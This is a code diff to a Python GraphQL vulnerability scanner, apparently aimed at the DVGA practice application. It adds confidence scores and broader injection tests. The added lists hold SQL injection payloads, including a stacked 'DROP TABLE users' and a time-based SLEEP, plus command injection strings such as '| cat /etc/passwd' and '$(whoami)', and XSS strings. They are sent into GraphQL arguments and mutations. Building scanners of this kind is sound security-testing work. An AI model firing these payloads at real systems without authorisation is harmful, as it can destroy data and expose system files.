@@ -144,6 +144,7 @@ class GraphQLScanner:
                                 sensitive_types.append(name)
 
                         severity = 'HIGH' if sensitive_types else 'MEDIUM'
+                        confidence = 0.98 if sensitive_types else 0.90
 
                         self.vulnerabilities.append({
                             'type': 'GraphQL Introspection Enabled',
@@ -151,7 +152,8 @@ class GraphQLScanner:
                             'description': f'GraphQL introspection is enabled, exposing {types_count} types including: {", ".join(sensitive_types[:5])}',
                             'url': self.graphql_endpoint,
                             'recommendation': 'Disable introspection in production',
-                            'verification': f'curl -X POST "{self.graphql_endpoint}" -H "Content-Type: application/json" -d \'{{"query": "{self.INTROSPECTION_QUERY[:50]}..."}}\''
+                            'verification': f'curl -X POST "{self.graphql_endpoint}" -H "Content-Type: application/json" -d \'{{"query": "{self.INTROSPECTION_QUERY[:50]}..."}}\'',
+                            'confidence': confidence
                         })
 
                         return True
@@ -166,17 +168,143 @@ class GraphQLScanner:
         return False
 
     def test_graphql_injection(self):
-        """Test for GraphQL injection"""
+        """Test for GraphQL injection - works with or without introspection"""
         print("[*] Testing GraphQL injection...")
 
-        injection_payloads = [
-            '1\' OR \'1\'=\'1',
-            '1" OR "1"="1',
-            '{__typename}',
-            'union{__typename}',
+        # Common GraphQL queries to try (from DVGA and other apps)
+        common_queries = [
+            ('pastes', 'pastes { id title content }'),
+            ('paste', 'paste(id: "1") { id title content }'),
+            ('users', 'users { id username email }'),
+            ('user', 'user(id: 1) { id username }'),
+            ('me', 'me { id username }'),
+            ('allPastes', 'allPastes { id title }'),
+            ('search', 'search(query: "test") { id }'),
         ]
 
-        # If we have schema, test on actual fields
+        # SQL injection payloads
+        sqli_payloads = [
+            ("' OR '1'='1", "SQLi single quote"),
+            ('" OR "1"="1', "SQLi double quote"),
+            ("1; DROP TABLE users--", "SQLi stacked query"),
+            ("' UNION SELECT NULL--", "SQLi union"),
+            ("1' AND SLEEP(5)--", "SQLi time-based"),
+        ]
+
+        # Command injection payloads
+        cmdi_payloads = [
+            ("; ls", "CMDi semicolon"),
+            ("| cat /etc/passwd", "CMDi pipe"),
+            ("$(whoami)", "CMDi command substitution"),
+            ("`id`", "CMDi backticks"),
+        ]
+
+        # XSS payloads
+        xss_payloads = [
+            ("<script>alert(1)</script>", "XSS script tag"),
+            ("<img src=x onerror=alert(1)>", "XSS img onerror"),
+            ("javascript:alert(1)", "XSS javascript uri"),
+        ]
+
+        # First, try to find working queries
+        working_queries = []
+        for name, query in common_queries:
+            try:
+                resp = self.session.post(
+                    self.graphql_endpoint,
+                    json={'query': f'{{ {query} }}'},
+                    timeout=5,
+                    verify=False
+                )
+                if resp.status_code == 200:
+                    data = resp.json()
+                    if 'data' in data and data['data'].get(name) is not None:
+                        working_queries.append((name, query))
+                        print(f"[+] Found working query: {name}")
+            except:
+                pass
+
+        # Test injection on working queries
+        for field_name, base_query in working_queries[:3]:
+            # Test SQLi
+            for payload, desc in sqli_payloads:
+                try:
+                    # Try different injection points
+                    test_queries = [
+                        f'{{ {field_name}(filter: "{payload}") {{ id }} }}',
+                        f'{{ {field_name}(search: "{payload}") {{ id }} }}',
+                        f'{{ paste(title: "{payload}") {{ id content }} }}',
+                        f'{{ createPaste(title: "{payload}", content: "test") {{ id }} }}',
+                    ]
+                    
+                    for test_query in test_queries:
+                        resp = self.session.post(
+                            self.graphql_endpoint,
+                            json={'query': test_query},
+                            timeout=5,
+                            verify=False
+                        )
+                        
+                        if resp.status_code == 200:
+                            data = resp.json()
+                            response_text = str(data).lower()
+                            
+                            # Check for SQL error indicators
+                            sql_errors = ['sql', 'syntax error', 'mysql', 'postgresql', 'sqlite', 'database', 'query']
+                            if any(err in response_text for err in sql_errors):
+                                self.vulnerabilities.append({
+                                    'type': f'GraphQL SQL Injection ({desc})',
+                                    'severity': 'CRITICAL',
+                                    'description': f'SQL injection via GraphQL query. Error message indicates database interaction.',
+                                    'url': self.graphql_endpoint,
+                                    'payload': payload,
+                                    'query': test_query,
+                                    'recommendation': 'Use parameterized queries, sanitize all input',
+                                    'confidence': 0.85
+                                })
+                                print(f"[!] SQL Injection found: {desc}")
+                except:
+                    pass
+
+            # Test Command Injection
+            for payload, desc in cmdi_payloads:
+                try:
+                    test_queries = [
+                        f'{{ importPaste(host: "localhost", port: 80, path: "{payload}") {{ result }} }}',
+                        f'{{ systemDiagnostics(cmd: "{payload}") }}',
+                        f'{{ importPaste(host: "127.0.0.1", path: "{payload}", port: 80) {{ result }} }}',
+                    ]
+                    
+                    for test_query in test_queries:
+                        resp = self.session.post(
+                            self.graphql_endpoint,
+                            json={'query': test_query},
+                            timeout=5,
+                            verify=False
+                        )
+                        
+                        if resp.status_code == 200:
+                            data = resp.json()
+                            response_text = str(data)
+                            
+                            # Check for command execution indicators
+                            if 'root:' in response_text or 'uid=' in response_text or '/bin/' in response_text:
+                                self.vulnerabilities.append({
+                                    'type': f'GraphQL Command Injection ({desc})',
+                                    'severity': 'CRITICAL',
+                                    'description': f'Command injection via GraphQL mutation/query. System commands executed.',
+                                    'url': self.graphql_endpoint,
+                                    'payload': payload,
+                                    'query': test_query,
+                                    'evidence': response_text[:500],
+                                    'recommendation': 'Never pass user input to system commands, use allowlists',
+                                    'confidence': 0.95
+                                })
+                                print(f"[!] Command Injection found: {desc}")
+                except:
+                    pass
+
+        # If we have schema, also test on discovered fields
         if self.schema:
             query_type = self.schema.get('queryType', {}).get('name', 'Query')
             
@@ -187,7 +315,7 @@ class GraphQLScanner:
                     for field in fields[:3]:  # Test first 3 fields
                         field_name = field.get('name')
                         
-                        for payload in injection_payloads:
+                        for payload, desc in sqli_payloads:
                             try:
                                 query = {
                                     'query': f'{{ {field_name}(id: "{payload}") {{ __typename }} }}'
@@ -203,15 +331,15 @@ class GraphQLScanner:
                                         errors = str(data['errors']).lower()
                                         if any(keyword in errors for keyword in ['sql', 'syntax', 'query', 'database']):
                                             self.vulnerabilities.append({
-                                                'type': 'GraphQL Injection',
-                                                'severity': 'HIGH',
-                                                'description': f'Field "{field_name}" may be vulnerable to injection',
+                                                'type': f'GraphQL SQL Injection ({desc})',
+                                                'severity': 'CRITICAL',
+                                                'description': f'Field "{field_name}" may be vulnerable to SQL injection via schema introspection',
                                                 'url': self.graphql_endpoint,
                                                 'payload': payload,
                                                 'recommendation': 'Use parameterized queries and input validation',
-                                                'verification': f'curl -X POST "{self.graphql_endpoint}" -H "Content-Type: application/json" -d \'{{"query": "{query["query"]}"}}\''
+                                                'confidence': 0.85
                                             })
-                                            print(f"[!] Possible injection in field: {field_name}")
+                                            print(f"[!] SQL injection in field: {field_name}")
                                             return
 
                             except Exception as e:
